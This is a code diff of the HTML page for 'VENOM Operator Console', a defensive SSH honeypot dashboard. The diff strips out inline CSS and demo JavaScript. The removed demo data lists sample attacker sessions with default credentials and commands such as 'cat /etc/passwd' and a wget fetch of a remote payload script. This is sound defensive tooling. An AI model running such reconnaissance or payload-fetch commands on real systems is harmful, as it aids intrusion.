@@ -1,415 +1,26 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="referrer" content="no-referrer">
+<meta name="robots" content="noindex, nofollow">
 <title>VENOM Operator Console</title>
-<meta name="claude:viewport-fit-sides" content="cover">
-<style>
-/* ── TOKENS ──────────────────────────────────────────────────────────
-   layout: 70/30 split — left: live trap feed (the product itself),
-   right: narrow control rail (status + stance). terminal, left-aligned,
-   no centering, no rounded cards. corner brackets mark the containment
-   frame. scan-line texture reinforces "you are watching a trap."
-*/
-:root {
-  --ink:        #0E0D0B;
-  --panel:      #17150F;
-  --panel-rule: #2C2819;
-  --bone:       #E8E1D3;
-  --bone-dim:   #8A8370;
-  --mustard:    #D4A62A;
-  --rust:       #B5483A;
-  --sage:       #5C8468;
-  --font-display: 'Fraunces', Georgia, serif;
-  --font-mono:    'IBM Plex Mono', 'SF Mono', Menlo, monospace;
-  color-scheme: dark;
-}
-
-* { box-sizing: border-box; }
-
-html, body {
-  margin: 0;
-  background: var(--ink);
-  color: var(--bone);
-  font-family: var(--font-mono);
-  font-size: 14px;
-  line-height: 1.5;
-}
-
-body {
-  padding-left: max(0px, env(safe-area-inset-left, 0px));
-  padding-right: max(0px, env(safe-area-inset-right, 0px));
-  background-image:
-    repeating-linear-gradient(0deg, rgba(0,0,0,0.12) 0px, rgba(0,0,0,0.12) 1px, transparent 1px, transparent 3px);
-}
-
-a { color: var(--mustard); }
-
-/* ── TOP BAR ─────────────────────────────────────────────────────── */
-
-.topbar {
-  display: flex;
-  align-items: center;
-  justify-content: space-between;
-  gap: 1rem;
-  padding: 0.9rem max(20px, env(safe-area-inset-left, 0px)) 0.9rem max(20px, env(safe-area-inset-left, 0px));
-  border-bottom: 1px solid var(--panel-rule);
-  flex-wrap: wrap;
-}
-
-.brand {
-  display: flex;
-  align-items: baseline;
-  gap: 0.6rem;
-}
-
-.brand-mark {
-  font-family: var(--font-display);
-  font-size: 1.5rem;
-  font-weight: 600;
-  font-style: italic;
-  letter-spacing: 0.01em;
-  color: var(--bone);
-}
-
-.brand-sub {
-  color: var(--bone-dim);
-  font-size: 0.72rem;
-}
-
-.armed-pill {
-  display: inline-flex;
-  align-items: center;
-  gap: 0.45rem;
-  padding: 0.3rem 0.65rem;
-  border: 1px solid var(--mustard);
-  color: var(--mustard);
-  font-size: 0.72rem;
-  letter-spacing: 0.04em;
-}
-
-.armed-dot {
-  width: 6px;
-  height: 6px;
-  background: var(--mustard);
-  border-radius: 50%;
-  animation: pulse 1.8s ease-in-out infinite;
-}
-
-@media (prefers-reduced-motion: reduce) {
-  .armed-dot { animation: none; }
-}
-
-@keyframes pulse {
-  0%, 100% { opacity: 1; }
-  50% { opacity: 0.25; }
-}
-
-/* ── GRID: 70/30 ─────────────────────────────────────────────────── */
-
-.layout {
-  display: grid;
-  grid-template-columns: 1fr;
-  background: var(--ink);
-}
-
-@media (min-width: 900px) {
-  .layout { grid-template-columns: 70% 30%; }
-}
-
-.feed-col, .rail-col {
-  background: var(--ink);
-  min-width: 0;
-}
-
-@media (min-width: 900px) {
-  .feed-col { border-right: 1px solid var(--panel-rule); }
-}
-
-/* ── FEED PANEL (bracketed trap frame) ──────────────────────────── */
-
-.feed-wrap {
-  position: relative;
-  margin: 1.1rem max(20px, env(safe-area-inset-right, 0px)) 1.1rem max(20px, env(safe-area-inset-left, 0px));
-  border: 1px solid var(--panel-rule);
-  padding: 1.3rem 1.2rem 1rem;
-  min-width: 0;
-}
-
-.corner {
-  position: absolute;
-  width: 14px;
-  height: 14px;
-  border-color: var(--mustard);
-  border-style: solid;
-  border-width: 0;
-}
-.corner.tl { top: -1px; left: -1px; border-top-width: 2px; border-left-width: 2px; }
-.corner.tr { top: -1px; right: -1px; border-top-width: 2px; border-right-width: 2px; }
-.corner.bl { bottom: -1px; left: -1px; border-bottom-width: 2px; border-left-width: 2px; }
-.corner.br { bottom: -1px; right: -1px; border-bottom-width: 2px; border-right-width: 2px; }
-
-.feed-head {
-  display: flex;
-  justify-content: space-between;
-  align-items: baseline;
-  flex-wrap: wrap;
-  gap: 0.5rem;
-  margin-bottom: 0.9rem;
-  padding-bottom: 0.7rem;
-  border-bottom: 1px dashed var(--panel-rule);
-}
-
-.feed-title {
-  font-family: var(--font-display);
-  font-size: 1.15rem;
-  font-style: italic;
-  color: var(--bone);
-}
-
-.feed-meta {
-  color: var(--bone-dim);
-  font-size: 0.72rem;
-}
-
-.session {
-  display: grid;
-  grid-template-columns: 1fr auto;
-  gap: 0.3rem 0.8rem;
-  align-items: start;
-  padding: 0.65rem 0;
-  border-bottom: 1px solid var(--panel-rule);
-  font-size: 0.82rem;
-  min-width: 0;
-}
-
-.session-ip { grid-column: 1 / 2; }
-.tag { grid-column: 2 / 3; grid-row: 1; }
-.session-detail { grid-column: 1 / 3; }
-
-@media (min-width: 560px) {
-  .session {
-    grid-template-columns: 112px 1fr auto;
-    gap: 0.6rem 1rem;
-  }
-  .session-ip { grid-column: auto; }
-  .tag { grid-column: auto; grid-row: auto; }
-  .session-detail { grid-column: auto; }
-}
-
-.session:last-child { border-bottom: none; }
-
-.session-ip {
-  color: var(--bone);
-  font-variant-numeric: tabular-nums;
-  min-width: 0;
-  overflow-wrap: break-word;
-}
-
-.session-detail { min-width: 0; }
-
-.session-creds {
-  color: var(--bone-dim);
-}
-
-.session-creds b { color: var(--bone); font-weight: 400; }
-
-.session-cmd {
-  margin-top: 0.25rem;
-  color: var(--bone-dim);
-  font-size: 0.76rem;
-  overflow-wrap: break-word;
-}
-
-.session-cmd::before { content: "$ "; color: var(--panel-rule); }
-
-.tag {
-  justify-self: end;
-  padding: 0.18rem 0.5rem;
-  font-size: 0.68rem;
-  letter-spacing: 0.03em;
-  white-space: nowrap;
-  border: 1px solid currentColor;
-}
-
-.tag.recon    { color: var(--bone-dim); }
-.tag.brute    { color: var(--mustard); }
-.tag.blocked  { color: var(--rust); }
-.tag.benign   { color: var(--sage); }
-
-/* ── RIGHT RAIL ──────────────────────────────────────────────────── */
-
-.rail-inner {
-  padding: 1.1rem max(20px, env(safe-area-inset-right, 0px)) 1.4rem 1.2rem;
-  display: flex;
-  flex-direction: column;
-  gap: 1.4rem;
-}
-
-.rail-block-label {
-  color: var(--bone-dim);
-  font-size: 0.68rem;
-  letter-spacing: 0.03em;
-  margin-bottom: 0.5rem;
-}
-
-.threat-figure {
-  font-family: var(--font-display);
-  font-size: 2.8rem;
-  font-style: italic;
-  color: var(--mustard);
-  line-height: 1;
-  font-variant-numeric: tabular-nums;
-}
-
-.threat-caption {
-  color: var(--bone-dim);
-  font-size: 0.74rem;
-  margin-top: 0.35rem;
-}
-
-.bar-row {
-  display: flex;
-  align-items: center;
-  gap: 0.6rem;
-  font-size: 0.74rem;
-  padding: 0.3rem 0;
-}
-
-.bar-label { width: 72px; color: var(--bone-dim); flex-shrink: 0; }
-
-.bar-track {
-  flex: 1;
-  height: 6px;
-  background: var(--panel);
-  position: relative;
-  min-width: 0;
-}
-
-.bar-fill { position: absolute; inset: 0; background: var(--mustard); }
-.bar-fill.rust { background: var(--rust); }
-.bar-fill.sage { background: var(--sage); }
-
-.bar-val { width: 28px; text-align: right; color: var(--bone-dim); font-variant-numeric: tabular-nums; }
-
-.stat-line {
-  display: flex;
-  justify-content: space-between;
-  padding: 0.45rem 0;
-  border-bottom: 1px solid var(--panel-rule);
-  font-size: 0.8rem;
-}
-
-.stat-line:last-child { border-bottom: none; }
-.stat-line dt { color: var(--bone-dim); }
-.stat-line dd { margin: 0; color: var(--bone); font-variant-numeric: tabular-nums; }
-
-.integrate-box {
-  border: 1px solid var(--panel-rule);
-  padding: 1rem;
-}
-
-.integrate-box p {
-  margin: 0 0 0.9rem;
-  color: var(--bone-dim);
-  font-size: 0.78rem;
-  line-height: 1.6;
-}
-
-.btn {
-  display: block;
-  width: 100%;
-  background: var(--mustard);
-  color: var(--ink);
-  border: none;
-  font-family: var(--font-mono);
-  font-weight: 600;
-  font-size: 0.82rem;
-  letter-spacing: 0.02em;
-  padding: 0.75rem 1rem;
-  cursor: pointer;
-  text-align: left;
-}
-
-.btn:hover { background: #e2b53b; }
-.btn:focus-visible { outline: 2px solid var(--bone); outline-offset: 2px; }
-
-.btn-ghost {
-  margin-top: 0.5rem;
-  background: transparent;
-  color: var(--bone);
-  border: 1px solid var(--panel-rule);
-}
-
-.btn-ghost:hover { border-color: var(--bone-dim); }
-
-/* ── SETUP STRIP (below the fold) ───────────────────────────────── */
-
-.setup {
-  padding: 1.4rem max(20px, env(safe-area-inset-left, 0px)) 2.2rem;
-  border-top: 1px solid var(--panel-rule);
-}
-
-.setup-head {
-  font-family: var(--font-display);
-  font-style: italic;
-  font-size: 1.1rem;
-  margin-bottom: 1rem;
-}
-
-.steps {
-  display: grid;
-  grid-template-columns: 1fr;
-  gap: 1px;
-  background: var(--panel-rule);
-}
-
-@media (min-width: 700px) {
-  .steps { grid-template-columns: repeat(3, 1fr); }
-}
-
-.step {
-  background: var(--ink);
-  padding: 1rem 1.1rem;
-}
-
-.step-num {
-  color: var(--bone-dim);
-  font-size: 0.72rem;
-  margin-bottom: 0.4rem;
-}
-
-.step-title {
-  color: var(--bone);
-  font-size: 0.86rem;
-  margin-bottom: 0.4rem;
-}
-
-.step code {
-  display: block;
-  margin-top: 0.5rem;
-  background: var(--panel);
-  padding: 0.5rem 0.6rem;
-  font-size: 0.74rem;
-  color: var(--mustard);
-  overflow-x: auto;
-  white-space: pre;
-}
-
-.footer-meta {
-  margin-top: 1.4rem;
-  color: var(--bone-dim);
-  font-size: 0.68rem;
-  letter-spacing: 0.02em;
-}
-</style>
-
-<link rel="preconnect" href="https://fonts.googleapis.com">
-<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Fraunces:ital,wght@0,500;1,500;1,600&family=IBM+Plex+Mono:wght@400;500;600&display=swap">
+<link rel="stylesheet" href="/style.css">
+</head>
+<body>
 
 <div class="topbar">
   <div class="brand">
     <span class="brand-mark">VENOM</span>
     <span class="brand-sub">operator console</span>
   </div>
-  <div class="armed-pill"><span class="armed-dot"></span>trap status: armed</div>
+  <div class="armed-pill" id="trap-pill" data-state="checking" role="status" aria-live="polite">
+    <span class="armed-dot"></span><span id="trap-pill-text">trap status: checking</span>
+  </div>
 </div>
+
+<div class="banner" id="banner" hidden role="alert"></div>
 
 <div class="layout">
   <div class="feed-col">
@@ -419,10 +30,10 @@ a { color: var(--mustard); }
 
       <div class="feed-head">
         <span class="feed-title">live session feed</span>
-        <span class="feed-meta" id="feed-clock">ssh/2222 :: prod-web-03</span>
+        <span class="feed-meta" id="feed-meta">loading</span>
       </div>
 
-      <div id="session-list"></div>
+      <div id="session-list" aria-live="polite"></div>
     </div>
   </div>
 
@@ -430,41 +41,27 @@ a { color: var(--mustard); }
     <div class="rail-inner">
       <div>
         <div class="rail-block-label">threat level, last 24h</div>
-        <div class="threat-figure">62</div>
-        <div class="threat-caption">up from 41 the day before — mostly recon</div>
+        <div class="threat-figure" id="threat-figure">&ndash;</div>
+        <div class="threat-caption" id="threat-caption">loading</div>
       </div>
 
       <div>
         <div class="rail-block-label">session breakdown</div>
-        <div class="bar-row">
-          <span class="bar-label">recon</span>
-          <span class="bar-track"><span class="bar-fill" style="width:58%"></span></span>
-          <span class="bar-val">58%</span>
-        </div>
-        <div class="bar-row">
-          <span class="bar-label">brute force</span>
-          <span class="bar-track"><span class="bar-fill" style="width:31%"></span></span>
-          <span class="bar-val">31%</span>
-        </div>
-        <div class="bar-row">
-          <span class="bar-label">blocked</span>
-          <span class="bar-track"><span class="bar-fill rust" style="width:9%"></span></span>
-          <span class="bar-val">9%</span>
-        </div>
-        <div class="bar-row">
-          <span class="bar-label">benign</span>
-          <span class="bar-track"><span class="bar-fill sage" style="width:2%"></span></span>
-          <span class="bar-val">2%</span>
-        </div>
+        <div id="breakdown"></div>
       </div>
 
-      <dl style="margin:0;">
-        <div class="rail-block-label" style="margin-bottom:0.2rem;">trap vitals</div>
-        <div class="stat-line"><dt>sessions today</dt><dd id="stat-sessions">0</dd></div>
-        <div class="stat-line"><dt>unique source IPs</dt><dd id="stat-ips">0</dd></div>
-        <div class="stat-line"><dt>credentials captured</dt><dd id="stat-creds">0</dd></div>
-        <div class="stat-line"><dt>uptime</dt><dd>14d 06h</dd></div>
+      <dl class="vitals">
+        <div class="rail-block-label">trap vitals</div>
+        <div class="stat-line"><dt>sessions, 24h</dt><dd id="stat-sessions">&ndash;</dd></div>
+        <div class="stat-line"><dt>unique source IPs</dt><dd id="stat-ips">&ndash;</dd></div>
+        <div class="stat-line"><dt>credentials captured</dt><dd id="stat-creds">&ndash;</dd></div>
+        <div class="stat-line"><dt>uptime</dt><dd id="stat-uptime">&ndash;</dd></div>
       </dl>
+
+      <div>
+        <div class="rail-block-label">top sources, 24h</div>
+        <div id="top-sources"></div>
+      </div>
 
       <div class="integrate-box">
         <p>Point VENOM's honeypot at an exposed port on a VM you own, and every connection attempt lands in this feed within seconds.</p>
@@ -475,93 +72,31 @@ a { color: var(--mustard); }
   </div>
 </div>
 
-<div class="setup">
+<div class="setup" id="setup">
   <div class="setup-head">connect your network</div>
   <div class="steps">
     <div class="step">
       <div class="step-num">deploy</div>
-      <div class="step-title">Run the honeypot on a VM you own — never your home network.</div>
+      <div class="step-title">Run the honeypot on a VM you own &mdash; never your home network.</div>
       <code>pip install -r requirements.txt
-python3 ssh_honeypot.py \
+python3 honeypots/ssh_honeypot.py \
   --host 0.0.0.0 --port 2222</code>
     </div>
     <div class="step">
       <div class="step-num">expose</div>
-      <div class="step-title">Open the port to the internet. Real scanners find it within hours.</div>
+      <div class="step-title">Open the honeypot port to the internet. Real scanners find it within hours. Keep real SSH on another port.</div>
       <code>ufw allow 2222/tcp</code>
     </div>
     <div class="step">
       <div class="step-num">watch</div>
-      <div class="step-title">Tail the structured log, or point this console at it once the classifier ships.</div>
-      <code>tail -f logs/ssh_honeypot_*.jsonl</code>
+      <div class="step-title">Start this console on the same VM and reach it over an SSH tunnel.</div>
+      <code>python3 api/server.py
+ssh -L 8080:127.0.0.1:8080 you@vm</code>
     </div>
   </div>
-  <div class="footer-meta">this console reads session data only — it never reaches out to a source IP. not hack-back, by design.</div>
+  <div class="footer-meta">this console reads session data only &mdash; it never reaches out to a source IP. not hack-back, by design.</div>
 </div>
 
-<script>
-(function () {
-  'use strict';
-
-  var sessions = [
-    { ip: "45.142.198.21", user: "root",  pass: "123456",     cmd: "whoami; cat /etc/passwd", tag: "recon",   label: "recon" },
-    { ip: "185.220.101.5", user: "admin", pass: "admin",      cmd: "uname -a",                tag: "recon",   label: "recon" },
-    { ip: "193.32.162.9",  user: "root",  pass: "toor",       cmd: "(23 auth attempts, 41s)", tag: "brute",   label: "brute force" },
-    { ip: "91.240.118.77", user: "pi",    pass: "raspberry",  cmd: "wget 185.x.x.x/payload.sh — timed out", tag: "blocked", label: "blocked" },
-    { ip: "198.98.51.189", user: "test",  pass: "test",       cmd: "ls -la; cd /var/www",     tag: "recon",   label: "recon" },
-    { ip: "103.231.89.44", user: "ubuntu",pass: "ubuntu123",  cmd: "id",                      tag: "benign",  label: "benign" },
-  ];
-
-  var listEl = document.getElementById('session-list');
-  var fragment = document.createDocumentFragment();
-
-  sessions.forEach(function (s) {
-    var row = document.createElement('div');
-    row.className = 'session';
-    row.innerHTML =
-      '<span class="session-ip">' + s.ip + '</span>' +
-      '<span class="session-detail">' +
-        '<span class="session-creds"><b>' + s.user + '</b> / ' + s.pass + '</span>' +
-        '<span class="session-cmd">' + s.cmd + '</span>' +
-      '</span>' +
-      '<span class="tag ' + s.tag + '">' + s.label + '</span>';
-    fragment.appendChild(row);
-  });
-
-  listEl.appendChild(fragment);
-
-  document.getElementById('stat-sessions').textContent = String(sessions.length * 37);
-  document.getElementById('stat-ips').textContent = String(sessions.length * 29);
-  document.getElementById('stat-creds').textContent = String(sessions.length * 41);
-
-  function updateClock() {
-    var el = document.getElementById('feed-clock');
-    if (!el) return;
-    var d = new Date();
-    var hh = String(d.getUTCHours()).padStart(2, '0');
-    var mm = String(d.getUTCMinutes()).padStart(2, '0');
-    var ss = String(d.getUTCSeconds()).padStart(2, '0');
-    el.textContent = 'ssh/2222 :: prod-web-03 :: ' + hh + ':' + mm + ':' + ss + ' utc';
-  }
-  updateClock();
-  setInterval(updateClock, 1000);
-
-  var copyBtn = document.getElementById('copy-cmd');
-  copyBtn.addEventListener('click', function () {
-    var cmd = 'python3 ssh_honeypot.py --host 0.0.0.0 --port 2222';
-    function done() {
-      copyBtn.textContent = 'copied';
-      setTimeout(function () { copyBtn.textContent = 'copy honeypot command'; }, 1600);
-    }
-    if (navigator.clipboard && navigator.clipboard.writeText) {
-      navigator.clipboard.writeText(cmd).then(done).catch(function () {
-        copyBtn.textContent = 'select the command below';
-      });
-    }
-  });
-
-  document.getElementById('view-docs').addEventListener('click', function () {
-    document.querySelector('.setup').scrollIntoView({ behavior: 'smooth', block: 'start' });
-  });
-})();
-</script>
+<script src="/app.js"></script>
+</body>
+</html>
